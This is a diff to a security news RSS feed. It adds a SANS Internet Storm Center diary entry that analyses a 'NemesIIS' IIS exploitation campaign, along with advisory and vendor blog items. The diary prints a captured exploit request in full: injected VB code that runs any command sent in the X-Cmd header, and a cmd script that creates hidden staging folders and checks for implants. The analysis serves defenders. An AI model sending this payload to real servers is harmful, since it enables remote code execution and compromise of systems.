@@ -5,13 +5,106 @@
     <link>https://zeuz.github.io/pages/</link>
     <description>Filtered posts in the Security triggers category</description>
     <generator>rss-classifier</generator>
-    <lastBuildDate>Fri, 11 Dec 2026 18:43:11 +0000</lastBuildDate>
+    <lastBuildDate>Fri, 11 Dec 2026 21:00:20 +0000</lastBuildDate>
+    <item>
+      <title>NemesIIS Exploits Using Cmd-X Headers For Command Execution - Moving back to Infocon "Green", (Fri, Dec 11th) - SANS Internet Storm Center</title>
+      <link>https://isc.sans.edu/diary/rss/33616</link>
+      <description>&lt;p&gt;&lt;u&gt;&lt;em&gt;We decided to move the Infocon back to &amp;quot;Green&amp;quot;. As always, we use the Infocon to alert to changes and to draw attention to issues requiring immediate action. At this point, &amp;quot;NemesIIS&amp;quot;, &amp;quot;IIS2Bleed,&amp;quot; and related issues have reached &amp;quot;steady state&amp;quot;. We will keep monitoring and may move back to &amp;quot;Yellow&amp;quot; if there are significant new developments.&lt;/em&gt;&lt;/u&gt;&lt;/p&gt;
+&lt;p&gt;In the meantime, we are seeing a particular attack technique that uses the &amp;quot;X-Cmd&amp;quot; header to carry the code to be executed. Someone (sorry, lost the post) pointed this out on LinkedIn yesterday as well. We have seen this header off and on since August. But now it is&amp;nbsp;used by a particular Nemesis IIS-related campaign.&lt;/p&gt;
+&lt;p&gt;Here is the request URL:&lt;/p&gt;
+&lt;blockquote&gt;
+&lt;p&gt;&lt;code&gt;GET /(X(A))/HNHFea:&amp;rdquo;,1) #If P=0 End Sub Shared Sub New Dim r=HttpContext.Current.Response Dim o=CreateObject(&amp;ldquo;WScript.Shell&amp;rdquo;).Exec(HttpContext.Current.Request.Headers(&amp;ldquo;X-Cmd&amp;rdquo;)) r.Write(o.StdOut.ReadAll()):r.End End Sub Sub R(__ctrl) #Const P=1 #EndIf '/.../.../.../.../.../.../.../.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.14305.0_none_b50de10ff887351c/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\..\..\..\..\..\..\..\..\..\..\..\..\..\..?x HTTP/1.1&lt;br /&gt;
+Host: &amp;lt;REDACTED&amp;gt;&lt;br /&gt;
+User-Agent: Mozilla/5.0&lt;br /&gt;
+Connection: close&lt;br /&gt;
+X-Cmd: cmd /c md C:\ProgramData\WinHost 2&amp;gt;nul &amp;amp; attrib +h C:\ProgramData\WinHost 2&amp;gt;nul &amp;amp; echo x&amp;gt;C:\ProgramData\WinHost\p.tmp 2&amp;gt;nul &amp;amp; if exist C:\ProgramData\WinHost\p.tmp echo DIRA_OK &amp;amp; del /f /q C:\ProgramData\WinHost\p.tmp 2&amp;gt;nul &amp;amp; md C:\Windows\Temp\WinHost 2&amp;gt;nul &amp;amp; attrib +h C:\Windows\Temp\WinHost 2&amp;gt;nul &amp;amp; echo x&amp;gt;C:\Windows\Temp\WinHost\p.tmp 2&amp;gt;nul &amp;amp; if exist C:\Windows\Temp\WinHost\p.tmp echo DIRB_OK &amp;amp; del /f /q C:\Windows\Temp\WinHost\p.tmp 2&amp;gt;nul &amp;amp; md C:\Users\Public\WinHost 2&amp;gt;nul &amp;amp; attrib +h C:\Users\Public\WinHost 2&amp;gt;nul &amp;amp; echo x&amp;gt;C:\Users\Public\WinHost\p.tmp 2&amp;gt;nul &amp;amp; if exist C:\Users\Public\WinHost\p.tmp echo DIRC_OK &amp;amp; del /f /q C:\Users\Public\WinHost\p.tmp 2&amp;gt;nul &amp;amp; md C:\Windows\Microsoft.NET\Framework64\v4.0.30319\WinHost 2&amp;gt;nul &amp;amp; attrib +h C:\Windows\Microsoft.NET\Framework64\v4.0.30319\WinHost 2&amp;gt;nul &amp;amp; echo x&amp;gt;C:\Windows\Microsoft.NET\Framework64\v4.0.30319\WinHost\p.tmp 2&amp;gt;nul &amp;amp; if exist C:\Windows\Microsoft.NET\Framework64\v4.0.30319\WinHost\p.tmp echo DIRD_OK &amp;amp; del /f /q C:\Windows\Microsoft.NET\Framework64\v4.0.30319\WinHost\p.tmp 2&amp;gt;nul &amp;amp; md C:\Windows\Temp 2&amp;gt;nul &amp;amp; attrib +h C:\Windows\Temp 2&amp;gt;nul &amp;amp; echo x&amp;gt;C:\Windows\Temp\p.tmp 2&amp;gt;nul &amp;amp; if exist C:\Windows\Temp\p.tmp echo DIRE_OK &amp;amp; del /f /q C:\Windows\Temp\p.tmp 2&amp;gt;nul &amp;amp; for %f in (&amp;quot;C:\ProgramData\WinHost\winhost.exe&amp;quot;) do @if &amp;quot;%~zf&amp;quot; EQU &amp;quot;5063680&amp;quot; echo WIN_THERE &amp;amp; for %f in (&amp;quot;C:\Windows\Temp\WinHost\winhost.exe&amp;quot;) do @if &amp;quot;%~zf&amp;quot; EQU &amp;quot;5063680&amp;quot; echo WIN_THERE &amp;amp; for %f in (&amp;quot;C:\Users\Public\WinHost\winhost.exe&amp;quot;) do @if &amp;quot;%~zf&amp;quot; EQU &amp;quot;5063680&amp;quot; echo WIN_THERE &amp;amp; for %f in (&amp;quot;C:\Windows\Microsoft.NET\Framework64\v4.0.30319\WinHost\winhost.exe&amp;quot;) do @if &amp;quot;%~zf&amp;quot; EQU &amp;quot;5063680&amp;quot; echo WIN_THERE &amp;amp; for %f in (&amp;quot;C:\Windows\Temp\winhost.exe&amp;quot;) do @if &amp;quot;%~zf&amp;quot; EQU &amp;quot;5063680&amp;quot; echo WIN_THERE &amp;amp; for %f in (&amp;quot;C:\ProgramData\WinHost\agent.exe&amp;quot;) do @if &amp;quot;%~zf&amp;quot; EQU &amp;quot;11773952&amp;quot; echo AGENT_THERE &amp;amp; for %f in (&amp;quot;C:\Windows\Temp\WinHost\agent.exe&amp;quot;) do @if &amp;quot;%~zf&amp;quot; EQU &amp;quot;11773952&amp;quot; echo AGENT_THERE &amp;amp; for %f in (&amp;quot;C:\Users\Public\WinHost\agent.exe&amp;quot;) do @if &amp;quot;%~zf&amp;quot; EQU &amp;quot;11773952&amp;quot; echo AGENT_THERE &amp;amp; for %f in (&amp;quot;C:\Windows\Microsoft.NET\Framework64\v4.0.30319\WinHost\agent.exe&amp;quot;) do @if &amp;quot;%~zf&amp;quot; EQU &amp;quot;11773952&amp;quot; echo AGENT_THERE &amp;amp; for %f in (&amp;quot;C:\Windows\Temp\agent.exe&amp;quot;) do @if &amp;quot;%~zf&amp;quot; EQU &amp;quot;11773952&amp;quot; echo AGENT_THERE&lt;/code&gt;&lt;/p&gt;
+&lt;/blockquote&gt;
+&lt;p&gt;Let's start with the URL and format it a bit nicer:&lt;/p&gt;
+&lt;blockquote&gt;
+&lt;p&gt;&lt;code&gt;/(X(A))/&lt;br /&gt;
+&amp;nbsp; &amp;nbsp; HNHFea:&amp;rdquo;,1)&lt;br /&gt;
+&amp;nbsp; &amp;nbsp; #If P=0 End Sub&lt;br /&gt;
+&amp;nbsp; &amp;nbsp; Shared Sub New&lt;br /&gt;
+&amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; Dim r=HttpContext.Current.Response&lt;br /&gt;
+&amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; Dim o=CreateObject(&amp;ldquo;WScript.Shell&amp;rdquo;).Exec(HttpContext.Current.Request.Headers(&amp;ldquo;X-Cmd&amp;rdquo;))&lt;br /&gt;
+&amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; r.Write(o.StdOut.ReadAll()):r.End&lt;br /&gt;
+&amp;nbsp; &amp;nbsp; End Sub&lt;br /&gt;
+&amp;nbsp; &amp;nbsp; Sub R(__ctrl)&lt;br /&gt;
+&amp;nbsp; &amp;nbsp; #Const P=1&lt;br /&gt;
+&amp;nbsp; &amp;nbsp; #EndIf&lt;/code&gt;&lt;br /&gt;
+&amp;nbsp;&amp;nbsp;&lt;/p&gt;
+&lt;/blockquote&gt;
+&lt;p&gt;The actual NemesIIS exploit just reads the content of the X-Cmd header and executes it. This makes it easy to send different commands. The URL stays the same, and only the X-Cmd header is modified. In our case, pretty printing the X-Cmd header leads to:&lt;/p&gt;
+&lt;blockquote&gt;
+&lt;p&gt;&lt;code&gt;cmd /c&lt;/code&gt;&lt;/p&gt;
+&lt;p&gt;&lt;code&gt;:: ?? Stage 1: test which directories are writable ??????????????????????&lt;/code&gt;&lt;/p&gt;
+&lt;p&gt;&lt;code&gt;:: A: C:\ProgramData\WinHost&lt;br /&gt;
+md C:\ProgramData\WinHost 2&amp;gt;nul &amp;amp;&lt;br /&gt;
+attrib +h C:\ProgramData\WinHost 2&amp;gt;nul &amp;amp;&lt;br /&gt;
+echo x&amp;gt;C:\ProgramData\WinHost\p.tmp 2&amp;gt;nul &amp;amp;&lt;br /&gt;
+if exist C:\ProgramData\WinHost\p.tmp echo DIRA_OK &amp;amp;&lt;br /&gt;
+del /f /q C:\ProgramData\WinHost\p.tmp 2&amp;gt;nul &amp;amp;&lt;/code&gt;&lt;/p&gt;
+&lt;p&gt;&lt;code&gt;:: B: C:\Windows\Temp\WinHost&lt;br /&gt;
+md C:\Windows\Temp\WinHost 2&amp;gt;nul &amp;amp;&lt;br /&gt;
+attrib +h C:\Windows\Temp\WinHost 2&amp;gt;nul &amp;amp;&lt;br /&gt;
+echo x&amp;gt;C:\Windows\Temp\WinHost\p.tmp 2&amp;gt;nul &amp;amp;&lt;br /&gt;
+if exist C:\Windows\Temp\WinHost\p.tmp echo DIRB_OK &amp;amp;&lt;br /&gt;
+del /f /q C:\Windows\Temp\WinHost\p.tmp 2&amp;gt;nul &amp;amp;&lt;/code&gt;&lt;/p&gt;
+&lt;p&gt;&lt;code&gt;:: C: C:\Users\Public\WinHost&lt;br /&gt;
+md C:\Users\Public\WinHost 2&amp;gt;nul &amp;amp;&lt;br /&gt;
+attrib +h C:\Users\Public\WinHost 2&amp;gt;nul &amp;amp;&lt;br /&gt;
+echo x&amp;gt;C:\Users\Public\WinHost\p.tmp 2&amp;gt;nul &amp;amp;&lt;br /&gt;
+if exist C:\Users\Public\WinHost\p.tmp echo DIRC_OK &amp;amp;&lt;br /&gt;
+del /f /q C:\Users\Public\WinHost\p.tmp 2&amp;gt;nul &amp;amp;&lt;/code&gt;&lt;/p&gt;
+&lt;p&gt;&lt;code&gt;:: D: C:\Windows\Microsoft.NET\Framework64\v4.0.30319\WinHost&lt;br /&gt;
+md C:\Windows\Microsoft.NET\Framework64\v4.0.30319\WinHost 2&amp;gt;nul &amp;amp;&lt;br /&gt;
+attrib +h C:\Windows\Microsoft.NET\Framework64\v4.0.30319\WinHost 2&amp;gt;nul &amp;amp;&lt;br /&gt;
+echo x&amp;gt;C:\Windows\Microsoft.NET\Framework64\v4.0.30319\WinHost\p.tmp 2&amp;gt;nul &amp;amp;&lt;br /&gt;
+if exist C:\Windows\Microsoft.NET\Framework64\v4.0.30319\WinHost\p.tmp echo DIRD_OK &amp;amp;&lt;br /&gt;
+del /f /q C:\Windows\Microsoft.NET\Framework64\v4.0.30319\WinHost\p.tmp 2&amp;gt;nul &amp;amp;&lt;/code&gt;&lt;/p&gt;
+&lt;p&gt;&lt;code&gt;:: E: C:\Windows\Temp&lt;br /&gt;
+md C:\Windows\Temp 2&amp;gt;nul &amp;amp;&lt;br /&gt;
+attrib +h C:\Windows\Temp 2&amp;gt;nul &amp;amp;&lt;br /&gt;
+echo x&amp;gt;C:\Windows\Temp\p.tmp 2&amp;gt;nul &amp;amp;&lt;br /&gt;
+if exist C:\Windows\Temp\p.tmp echo DIRE_OK &amp;amp;&lt;br /&gt;
+del /f /q C:\Windows\Temp\p.tmp 2&amp;gt;nul &amp;amp;&lt;/code&gt;&lt;/p&gt;
+&lt;p&gt;&lt;code&gt;:: ?? Stage 2: look for winhost.exe (size 5,063,680 bytes) ??????????????&lt;/code&gt;&lt;/p&gt;
+&lt;p&gt;&lt;code&gt;for %f in (&amp;quot;C:\ProgramData\WinHost\winhost.exe&amp;quot;) &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp;do @if &amp;quot;%~zf&amp;quot; EQU &amp;quot;5063680&amp;quot; echo WIN_THERE &amp;amp;&lt;br /&gt;
+for %f in (&amp;quot;C:\Windows\Temp\WinHost\winhost.exe&amp;quot;) &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; do @if &amp;quot;%~zf&amp;quot; EQU &amp;quot;5063680&amp;quot; echo WIN_THERE &amp;amp;&lt;br /&gt;
+for %f in (&amp;quot;C:\Users\Public\WinHost\winhost.exe&amp;quot;) &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; do @if &amp;quot;%~zf&amp;quot; EQU &amp;quot;5063680&amp;quot; echo WIN_THERE &amp;amp;&lt;br /&gt;
+for %f in (&amp;quot;C:\Windows\Microsoft.NET\Framework64\v4.0.30319\WinHost\winhost.exe&amp;quot;) do @if &amp;quot;%~zf&amp;quot; EQU &amp;quot;5063680&amp;quot; echo WIN_THERE &amp;amp;&lt;br /&gt;
+for %f in (&amp;quot;C:\Windows\Temp\winhost.exe&amp;quot;) &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; do @if &amp;quot;%~zf&amp;quot; EQU &amp;quot;5063680&amp;quot; echo WIN_THERE &amp;amp;&lt;/code&gt;&lt;/p&gt;
+&lt;p&gt;&lt;code&gt;:: ?? Stage 3: look for agent.exe (size 11,773,952 bytes) ???????????????&lt;/code&gt;&lt;/p&gt;
+&lt;p&gt;&lt;code&gt;for %f in (&amp;quot;C:\ProgramData\WinHost\agent.exe&amp;quot;) &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp;do @if &amp;quot;%~zf&amp;quot; EQU &amp;quot;11773952&amp;quot; echo AGENT_THERE &amp;amp;&lt;br /&gt;
+for %f in (&amp;quot;C:\Windows\Temp\WinHost\agent.exe&amp;quot;) &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; do @if &amp;quot;%~zf&amp;quot; EQU &amp;quot;11773952&amp;quot; echo AGENT_THERE &amp;amp;&lt;br /&gt;
+for %f in (&amp;quot;C:\Users\Public\WinHost\agent.exe&amp;quot;) &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; do @if &amp;quot;%~zf&amp;quot; EQU &amp;quot;11773952&amp;quot; echo AGENT_THERE &amp;amp;&lt;br /&gt;
+for %f in (&amp;quot;C:\Windows\Microsoft.NET\Framework64\v4.0.30319\WinHost\agent.exe&amp;quot;) do @if &amp;quot;%~zf&amp;quot; EQU &amp;quot;11773952&amp;quot; echo AGENT_THERE &amp;amp;&lt;br /&gt;
+for %f in (&amp;quot;C:\Windows\Temp\agent.exe&amp;quot;) &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; do @if &amp;quot;%~zf&amp;quot; EQU &amp;quot;11773952&amp;quot; echo AGENT_THERE&lt;/code&gt;&lt;/p&gt;
+&lt;/blockquote&gt;
+&lt;p&gt;This script searches several possible locations for an existing script and indicates success if found. The goal may be to avoid infecting a system multiple times or to verify whether a prior attempt to exploit succeeded.&lt;/p&gt;
+&lt;p&gt;&amp;nbsp;&lt;/p&gt;
+&lt;p&gt;&amp;nbsp;&lt;/p&gt;
+&lt;p&gt;&amp;nbsp;&lt;/p&gt;
+&lt;p&gt;-&lt;br /&gt;
+Johannes B. Ullrich, Ph.D. , Dean of Research, &lt;a href="https://sans.edu"&gt;SANS.edu&lt;/a&gt;&lt;br /&gt;
+&lt;a href="https://jbu.me/164"&gt;Twitter&lt;/a&gt;|&lt;/p&gt;
+ (c) SANS Internet Storm Center. https://isc.sans.edu Creative Commons Attribution-Noncommercial 3.0 United States License.</description>
+      <guid isPermaLink="false">5beb371ad81bbe46ac9cc077f672027be2f11a9cb454936a84b55e94106e3534</guid>
+      <pubDate>Fri, 11 Dec 2026 18:57:58 +0000</pubDate>
+    </item>
     <item>
       <title>Preventing Active NemesIIS (CVE-2026-142748) Exploitation with the Wiz Runtime Sensor - Wiz Blog</title>
       <link>https://www.wiz.io/blog/blocking-active-nemesiis-exploitation-with-the-wiz-sensor</link>
       <description>Stop active NemesIIS exploitation attempts in real time and keep your IIS workloads online while your team patches and reboots.</description>
       <guid isPermaLink="false">4e0cf12279522ed89226ccb13fd4e9b29ef40a4321f3f558f4ca27a08a9c4514</guid>
       <pubDate>Fri, 11 Dec 2026 16:13:38 +0000</pubDate>
+    </item>
+    <item>
+      <title>CVE-2026-105519 Microsoft Internet Information Services Remote Code Execution Vulnerability - Microsoft MSRC</title>
+      <link>https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-105519</link>
+      <description>In the Security Updates table, added Microsoft Visual Studio 2017 version 15.9, Microsoft Visual Studio 2019 version 16.11, Microsoft Visual Studio 2022 version 17.14, and Microsoft Visual Studio 2026 versions 18.11 and 18.13 because these products are also affected by this vulnerability. Microsoft strongly recommends that customers using these products install the updates to be fully protected from the vulnerability.</description>
+      <guid isPermaLink="false">f83754dedbf59331955df4417274c44200096410bf59181ab952d27a99cf2deb</guid>
+      <pubDate>Fri, 11 Dec 2026 16:00:00 +0000</pubDate>
     </item>
     <item>
       <title>Hackers Begin Probing Microsoft IIS2Bleed Flaw as NemesIIS Attacks Hit Over 3,200 Servers - The Hacker News</title>
